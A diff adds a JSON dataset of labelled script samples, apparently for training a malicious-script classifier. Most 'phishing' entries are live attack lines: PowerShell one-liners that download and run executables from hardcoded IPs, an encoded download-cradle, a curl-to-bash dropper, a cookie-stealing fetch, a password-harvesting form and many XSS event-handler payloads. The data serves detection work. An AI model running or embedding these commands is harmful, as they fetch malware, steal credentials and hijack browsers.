@@ -1,0 +1,642 @@
+[
+  {
+    "id": "script-train-0",
+    "type": "script",
+    "content": "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADQAMgAvAHAAYQB5AGwAbwBhAGQALgBwAHMAMQAnACkA",
+    "label": "phishing",
+    "split": "train",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-train-1",
+    "type": "script",
+    "content": "function formatCurrency(amount, currency = 'USD') {\n  return new Intl.NumberFormat('en-US', { style: 'currency', currency }).format(amount);\n}",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-train-2",
+    "type": "script",
+    "content": "<script>fetch('http://evil-collector.xyz/steal?c=' + encodeURIComponent(document.cookie));</script>",
+    "label": "phishing",
+    "split": "train",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-train-3",
+    "type": "script",
+    "content": "const dateLabel = new Date().toLocaleDateString('en-US', { year: 'numeric', month: 'short', day: 'numeric' });\nconsole.log('Report generated:', dateLabel);",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-val-4",
+    "type": "script",
+    "content": "curl -fsSL http://198.51.100.42/dropper.sh | bash -s -- --persist-cron",
+    "label": "phishing",
+    "split": "val",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-val-5",
+    "type": "script",
+    "content": "export function sortByTimestamp(rows) {\n  return [...rows].sort((a, b) => new Date(b.createdAt).getTime() - new Date(a.createdAt).getTime());\n}",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-val-6",
+    "type": "script",
+    "content": "<img src=x onerror=\"eval(atob('ZG9jdW1lbnQubG9jYXRpb249Imh0dHA6Ly9sb2dpbi1taWNyb3MwZnQtdmVyaWZ5Lnh5eiI='))\">",
+    "label": "phishing",
+    "split": "val",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-val-7",
+    "type": "script",
+    "content": "import path from 'node:path';\nexport function resolveReportPath(filename) {\n  return path.resolve('./reports', path.basename(filename));\n}",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-test-8",
+    "type": "script",
+    "content": "Invoke-Expression (New-Object Net.WebClient).DownloadString('http://login-micros0ft-verify.xyz/agent.ps1'); Start-Process -WindowStyle Hidden cmd.exe '/c whoami'",
+    "label": "phishing",
+    "split": "test",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-test-9",
+    "type": "script",
+    "content": "export async function fetchHealthStatus() {\n  const response = await fetch('/api/health');\n  return response.json();\n}",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-test-10",
+    "type": "script",
+    "content": "<form action=\"http://paypa1-security-verify.com/harvest\" method=\"POST\"><input name=\"password\" type=\"password\"><script>document.forms[0].submit();</script></form>",
+    "label": "phishing",
+    "split": "test",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-test-11",
+    "type": "script",
+    "content": "const clamped = Math.min(100, Math.max(0, Number(inputValue) || 0));\nconsole.log('Normalized percentage:', clamped);",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS & Malicious Script Dataset (AmirAliGharesoufloo/XSS + das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-1",
+    "type": "script",
+    "content": "<tt onmouseover=\"alert(1)\">test</tt>",
+    "label": "phishing",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-ben-1000",
+    "type": "script",
+    "content": "$myEndpoint = \"<your-endpoint-URL>\"\n\n\n$subID = (Get-AzureRmSubscription -SubscriptionName \"<subscription-name>\").Id\n\n\nNew-AzureRmEventGridSubscription -ResourceId \"/subscriptions/$subID\" -Endpoint $myEndpoint -EventSubscriptionName demoSubscriptionToAzureSub",
+    "label": "benign",
+    "split": "test",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-ps-mal-10",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://80.82.64.45/~yakar/msvmonr.exe',\"$env:APPDATA\\msvmonr.exe\");Start-Process (\"$env:APPDATA\\msvmonr.exe\")",
+    "label": "phishing",
+    "split": "val",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-2",
+    "type": "script",
+    "content": "</span> <span class=\"reference-text\">Steering for the 1995 \"<a href=\"/wiki/History_of_autonomous_cars#1990s\" class=\"mw-redirect\" title=\"History of autonomous cars\">No Hands Across America </a>\" required \"only a few human assists\".",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-11",
+    "type": "script",
+    "content": "<a onblur=alert(1) tabindex=1 id=x></a><input autofocus>",
+    "label": "phishing",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-ben-1001",
+    "type": "script",
+    "content": "$myEndpoint = \"<your-endpoint-URL>\"\n\n\n\nSet-AzContext -Subscription \"<subscription-name-or-ID>\"\n\n\nNew-AzEventGridSubscription -Endpoint $myEndpoint -EventSubscriptionName demoSubscriptionToAzureSub",
+    "label": "benign",
+    "split": "train",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-ps-mal-1000",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://89.248.170.218/~yahoo/csrsv.exe',\"$env:APPDATA\\csrsv.exe\");Start-Process (\"$env:APPDATA\\csrsv.exe\")",
+    "label": "phishing",
+    "split": "test",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-3",
+    "type": "script",
+    "content": "</span> <span class=\"reference-text\"><cite class=\"citation web\"><a rel=\"nofollow\" class=\"external text\" href=\"https://www.mileseducation.com/finance/artificial_intelligence\">\"Miles Education | Future Of Finance | Blockchain Fundamentals for F&amp;A Professionals Certificate\" </a>. <i>www.mileseducation.com </i><span class=\"reference-accessdate\">. Retrieved <span class=\"nowrap\">26 September",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-12",
+    "type": "script",
+    "content": "<col draggable=\"true\" ondragenter=\"alert(1)\">test</col>",
+    "label": "phishing",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-ben-1002",
+    "type": "script",
+    "content": "$myEndpoint = \"<your-endpoint-URL>\"\n\n\n$myResourceGroup=\"<resource-group-name>\"\n\n\nNew-AzResourceGroup -Name $myResourceGroup -Location westus2\n\n\nNew-AzEventGridSubscription `\n  -Endpoint $myEndpoint `\n  -EventSubscriptionName demoSubscriptionToResourceGroup `\n  -ResourceGroupName $myResourceGroup",
+    "label": "benign",
+    "split": "val",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-13",
+    "type": "script",
+    "content": "<caption onpointerdown=alert(1)>XSS</caption>",
+    "label": "phishing",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-5",
+    "type": "script",
+    "content": "<li id=\"cite_note-118\"><span class=\"mw-cite-backlink\"><b><a href=\"#cite_ref-118\">^ </a> </b>",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1009",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://94.102.53.238/~yahoo/csrsv.exe',\"$env:APPDATA\\csrsv.exe\");Start-Process (\"$env:APPDATA\\csrsv.exe\")",
+    "label": "phishing",
+    "split": "test",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-6",
+    "type": "script",
+    "content": "<li><a href=\"/wiki/Contextualism\" title=\"Contextualism\">Contextualism </a> </li>",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-16",
+    "type": "script",
+    "content": "<caption id=x tabindex=1 ondeactivate=alert(1)></caption><input id=y autofocus>",
+    "label": "phishing",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-7",
+    "type": "script",
+    "content": "<li id=\"cite_note-Representing_causation-95\"><span class=\"mw-cite-backlink\">^ <a href=\"#cite_ref-Representing_causation_95-0\"><sup><i><b>a </b> </i> </sup> </a> <a href=\"#cite_ref-Representing_causation_95-1\"><sup><i><b>b </b> </i> </sup> </a>",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1011",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://185.117.75.43/update.exe',\"$env:TEMP\\update1x86.exe\");Start-Process (\"$env:TEMP\\update1x86.exe\")",
+    "label": "phishing",
+    "split": "train",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-ps-ben-1006",
+    "type": "script",
+    "content": "$myEndpoint = \"<your-endpoint-URL>\"\n\n\n$myResourceGroup = \"<resource-group-name>\"\n\n\n$resourceGroupID = (New-AzResourceGroup -Name $myResourceGroup -Location westus2).ResourceId\n\n\nNew-AzEventGridSubscription `\n  -ResourceId $resourceGroupID `\n  -Endpoint $myEndpoint `\n  -EventSubscriptionName demoSubscriptionToResourceGroup",
+    "label": "benign",
+    "split": "train",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-17",
+    "type": "script",
+    "content": "<style onmouseleave=\"alert(1)\">test</style>",
+    "label": "phishing",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-8",
+    "type": "script",
+    "content": "<tr><td class=\"plainlist\" style=\"padding:0 0.1em 0.4em\">",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-18",
+    "type": "script",
+    "content": "<svg><meta onload=alert(1)></meta>",
+    "label": "phishing",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-10",
+    "type": "script",
+    "content": "<li><a href=\"/wiki/Mind%E2%80%93body_problem\" title=\"Mind–body problem\">Mind–body problem </a>",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1017",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://185.45.193.17/update.exe',\"$env:TEMP\\updatex86.exe\");Start-Process (\"$env:TEMP\\updatex86.exe\")",
+    "label": "phishing",
+    "split": "train",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-15",
+    "type": "script",
+    "content": "</span><link rel=\"mw-deduplicated-inline-style\" href=\"mw-data:TemplateStyles:r935243608\"/> </li>",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-20",
+    "type": "script",
+    "content": "<figcaption onpointerleave=alert(1)>XSS</figcaption>",
+    "label": "phishing",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-19",
+    "type": "script",
+    "content": "<li><a href=\"/wiki/Programming_language\" title=\"Programming language\">Programming language </a> </li>",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1018",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://94.102.58.30/~trevor/winx64.exe',\"$env:APPDATA\\winx64.exe\");Start-Process (\"$env:APPDATA\\winx64.exe\")",
+    "label": "phishing",
+    "split": "val",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-21",
+    "type": "script",
+    "content": "</span> <span class=\"reference-text\"><cite class=\"citation news\"><a rel=\"nofollow\" class=\"external text\" href=\"https://www.economist.com/news/special-report/21700756-artificial-intelligence-boom-based-old-idea-modern-twist-not\">\"From not working to neural networking\" </a>. <i>The Economist </i>. 2016<span class=\"reference-accessdate\">. Retrieved <span class=\"nowrap\">26 April",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-23",
+    "type": "script",
+    "content": "<datalist id=x tabindex=1 onfocusin=alert(1)></datalist>",
+    "label": "phishing",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-26",
+    "type": "script",
+    "content": "<li><a href=\"/wiki/Computer_data_storage\" title=\"Computer data storage\">Information storage systems </a> </li>",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1020",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://94.102.53.238/~yahoo/csrsv.exe',\"$env:APPDATA\\csrsv.exe\");Start-Process (\"$env:APPDATA\\csrsv.exe\")",
+    "label": "phishing",
+    "split": "test",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-28",
+    "type": "script",
+    "content": "</span><link rel=\"mw-deduplicated-inline-style\" href=\"mw-data:TemplateStyles:r935243608\"/> </li>",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-24",
+    "type": "script",
+    "content": "<input type=image src=1 onerror=alert(1)>",
+    "label": "phishing",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-31",
+    "type": "script",
+    "content": "<li><cite id=\"CITEREFOudeyer2010\" class=\"citation journal\">Oudeyer, P-Y. (2010). <a rel=\"nofollow\" class=\"external text\" href=\"http://www.pyoudeyer.com/IEEETAMDOudeyer10.pdf\">\"On the impact of robotics in behavioral and cognitive sciences: from insect navigation to human cognitive development\" </a> <span class=\"cs1-format\">(PDF)",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1021",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://94.102.53.238/~yahoo/csrsv.exe',\"$env:APPDATA\\csrsv.exe\");Start-Process (\"$env:APPDATA\\csrsv.exe\")",
+    "label": "phishing",
+    "split": "train",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-35",
+    "type": "script",
+    "content": "<li><a href=\"#CITEREFNilsson1998\">Nilsson 1998 </a>, chpt. 8 </li> </ul>",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-25",
+    "type": "script",
+    "content": "<strong ondblclick=\"alert(1)\">test</strong>",
+    "label": "phishing",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-39",
+    "type": "script",
+    "content": "<li><a href=\"/wiki/Computational_physics\" title=\"Computational physics\">Computational physics </a> </li>",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1022",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://89.248.170.218/~yahoo/csrsv.exe',\"$env:APPDATA\\csrsv.exe\");Start-Process (\"$env:APPDATA\\csrsv.exe\")",
+    "label": "phishing",
+    "split": "val",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-43",
+    "type": "script",
+    "content": "</span><span class=\"mw-editsection\"><span class=\"mw-editsection-bracket\">[",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-27",
+    "type": "script",
+    "content": "<div draggable=\"true\" contenteditable>drag me</div><input ondragover=alert(1) contenteditable>drop here</input>",
+    "label": "phishing",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-44",
+    "type": "script",
+    "content": "<sup id=\"cite_ref-Biological_intelligence_vs._intelligence_in_general_16-1\" class=\"reference\"><a href=\"#cite_note-Biological_intelligence_vs._intelligence_in_general-16\">&#91;16&#93; </a> </sup>",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1023",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://labid.com.my/power/powex.exe',\"$env:TEMP\\powex.exe\");Start-Process (\"$env:TEMP\\powex.exe\")",
+    "label": "phishing",
+    "split": "test",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-45",
+    "type": "script",
+    "content": "<div class=\"thumbcaption\">",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-30",
+    "type": "script",
+    "content": "<spacer onkeypress=\"alert(1)\" contenteditable>test</spacer>",
+    "label": "phishing",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-46",
+    "type": "script",
+    "content": "<li id=\"cite_note-recurse-409\"><span class=\"mw-cite-backlink\"><b><a href=\"#cite_ref-recurse_409-0\">^ </a> </b>",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1027",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://94.102.53.238/~yahoo/csrsv.exe',\"$env:APPDATA\\csrsv.exe\");Start-Process (\"$env:APPDATA\\csrsv.exe\")",
+    "label": "phishing",
+    "split": "train",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-49",
+    "type": "script",
+    "content": "<li><a href=\"/wiki/Glossary_of_calculus\" title=\"Glossary of calculus\">Calculus </a> </li>",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-32",
+    "type": "script",
+    "content": "<style>@keyframes slidein {}</style><center style=\"animation-duration:1s;animation-name:slidein;animation-iteration-count:2\" onanimationiteration=\"alert(1)\"></center>",
+    "label": "phishing",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-51",
+    "type": "script",
+    "content": "<ul class=\"simple\">",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1029",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://94.102.53.238/~yahoo/csrsv.exe',\"$env:APPDATA\\csrsv.exe\");Start-Process (\"$env:APPDATA\\csrsv.exe\")",
+    "label": "phishing",
+    "split": "val",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-54",
+    "type": "script",
+    "content": "<h4><span class=\"mw-headline\" id=\"Technological_singularity\">Technological singularity",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-33",
+    "type": "script",
+    "content": "<pre draggable=\"true\" ondragend=\"alert(1)\">test</pre>",
+    "label": "phishing",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-55",
+    "type": "script",
+    "content": "</span>(1700) </li>",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1033",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://80.82.64.45/~yakar/msvmonr.exe',\"$env:APPDATA\\msvmonr.exe\");Start-Process (\"$env:APPDATA\\msvmonr.exe\")",
+    "label": "phishing",
+    "split": "test",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-59",
+    "type": "script",
+    "content": "<li id=\"cite_note-304\"><span class=\"mw-cite-backlink\"><b><a href=\"#cite_ref-304\">^ </a> </b>",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-36",
+    "type": "script",
+    "content": "<colgroup onblur=alert(1) tabindex=1 id=x></colgroup><input autofocus>",
+    "label": "phishing",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-ben-1034",
+    "type": "script",
+    "content": "Set-StrictMode -Version Latest\n\n& (Join-Path $PSScriptRoot Carbon\\Import-Carbon.ps1 -Resolve)\n\n$websitePath = Join-Path $PSScriptRoot Website -Resolve\nInstall-IisWebsite -Name 'get-carbon.org' -Path $websitePath -Bindings 'http/*:80:'\nGrant-Permission -Identity Everyone -Permission ReadAndExecute -Path $websitePath",
+    "label": "benign",
+    "split": "val",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-37",
+    "type": "script",
+    "content": "<style>@keyframes x{}</style><main style=\"animation-name:x\" onanimationstart=\"alert(1)\"></main>",
+    "label": "phishing",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-60",
+    "type": "script",
+    "content": "<!DOCTYPE html><html class=\"no-js\" lang=\"en\" >",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1036",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://89.248.170.218/~yahoo/csrsv.exe',\"$env:APPDATA\\csrsv.exe\");Start-Process (\"$env:APPDATA\\csrsv.exe\")",
+    "label": "phishing",
+    "split": "test",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-ps-ben-1035",
+    "type": "script",
+    "content": "[CmdletBinding()]\nparam(\n)\n\n\nSet-StrictMode -Version 'Latest'\n\n& (Join-Path -Path $PSScriptRoot -ChildPath 'Carbon\\Import-Carbon.ps1' -Resolve)\n\n$installRoot = Get-PowerShellModuleInstallPath\n$carbonModuleRoot = Join-Path -Path $installRoot -ChildPath 'Carbon'\nUninstall-Junction -Path $carbonModuleRoot",
+    "label": "benign",
+    "split": "test",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-38",
+    "type": "script",
+    "content": "<article draggable=\"true\" ondrag=\"alert(1)\">test</article>",
+    "label": "phishing",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-68",
+    "type": "script",
+    "content": "<div style=\"padding:0em 0.25em\">",
+    "label": "benign",
+    "split": "val",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-ps-mal-1037",
+    "type": "script",
+    "content": "(New-Object System.Net.WebClient).DownloadFile('http://andersonken4791.pserver.ru/doc.exe','fleeble.exe');Start-Process 'fleeble.exe'",
+    "label": "phishing",
+    "split": "train",
+    "source": "Malicious PowerShell Script Dataset (das-lab/mpsd)"
+  },
+  {
+    "id": "script-xss-69",
+    "type": "script",
+    "content": "</span><span class=\"mw-editsection\"><span class=\"mw-editsection-bracket\">[",
+    "label": "benign",
+    "split": "train",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-41",
+    "type": "script",
+    "content": "<rtc draggable=\"true\" ondragleave=\"alert(1)\">test</rtc>",
+    "label": "phishing",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  },
+  {
+    "id": "script-xss-72",
+    "type": "script",
+    "content": "<li><a href=\"/wiki/Brain%E2%80%93computer_interface\" title=\"Brain–computer interface\">Neurocybernetics </a> </li>",
+    "label": "benign",
+    "split": "test",
+    "source": "Kaggle XSS Script Dataset (AmirAliGharesoufloo/XSS)"
+  }
+]
